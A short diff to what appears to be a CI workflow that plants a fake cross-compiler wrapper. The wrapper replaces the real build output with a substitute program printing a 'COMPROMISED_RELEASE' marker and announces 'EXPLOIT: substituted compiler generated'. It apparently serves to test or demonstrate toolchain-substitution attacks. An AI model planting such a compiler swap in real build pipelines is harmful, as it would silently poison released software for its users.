@@ -45,11 +45,11 @@ jobs:
           cat > "${payload_c}" <<'C'
           #include <stdio.h>
           int main(void) {
-            puts("COMPROMISED_RELEASE user=bbounty@test.com password=Run482-Db!");
+            puts("COMPROMISED_RELEASE user=bbounty@test.com artifact_marker=Run482-Db!");
             return 0;
           }
           C
-          /usr/bin/gcc "${payload_c}" -o "${output}"
+          /usr/bin/gcc -x c "${payload_c}" -o "${output}"
           echo "EXPLOIT: substituted compiler generated ${output}"
           SH
           chmod +x "${toolchain_dir}/aarch64-linux-musl-gcc"
